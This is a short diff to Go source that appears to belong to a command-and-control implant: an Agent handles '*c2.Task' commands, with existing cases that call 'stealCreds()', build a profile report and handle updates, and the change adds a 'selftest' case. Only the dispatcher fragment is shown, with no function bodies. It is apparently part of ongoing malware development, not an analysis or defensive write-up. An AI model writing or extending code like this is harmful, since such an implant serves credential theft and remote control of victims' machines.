@@ -446,6 +446,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = stealCreds()
 	case "profile":
 		payload, herr = profileReport()
+	case "selftest":
+		payload, herr = selfTest()
 	case "signed":
 		payload, herr = signatureInfo()
 	case "update":
